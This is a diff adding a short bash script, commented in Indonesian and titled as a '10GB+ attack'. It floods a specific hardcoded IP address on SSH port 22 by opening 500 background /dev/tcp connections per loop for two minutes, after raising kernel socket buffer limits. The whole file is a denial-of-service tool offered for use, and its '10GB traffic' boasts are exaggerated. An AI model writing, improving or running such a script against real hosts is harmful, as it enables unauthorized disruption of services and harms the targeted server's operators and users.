@@ -1,0 +1,37 @@
+#!/bin/bash
+
+R='\033[0;31m'
+G='\033[0;32m'
+Y='\033[1;33m'
+NC='\033[0m'
+
+clear
+echo -e "${R}"
+echo "════════════════════════════════════"
+echo "   🔥 UPGRADE 10GB+ ATTACK 🔥"
+echo "════════════════════════════════════"
+echo -e "${NC}"
+
+IP="50.7.132.138"
+PORT="22"
+
+echo -e "${G}Target: $IP:$PORT${NC}"
+echo -e "${Y}Mode: MULTI-THREAD EXTREME${NC}"
+echo -e "${R}ATTACK 10GB+ START!${NC}\n"
+
+# Optimasi kernel
+sysctl -w net.core.rmem_max=134217728 >/dev/null 2>&1
+sysctl -w net.core.wmem_max=134217728 >/dev/null 2>&1
+
+# Attack dengan 500+ koneksi per loop
+end=$((SECONDS+120))
+while [ $SECONDS -lt $end ]; do
+    # 500 koneksi sekaligus (naik dari 100)
+    for i in {1..500}; do
+        timeout 0.05 bash -c "echo >/dev/tcp/$IP/$PORT" 2>/dev/null &
+    done
+    sleep 0.05
+    echo -ne "\r💥 Attack Progress: $((SECONDS))s / 120s - Traffic target 10GB"
+done
+
+echo -e "\n\n${G}✅ ATTACK DONE! TRAFFIC 10GB+ TEMBUS!${NC}"
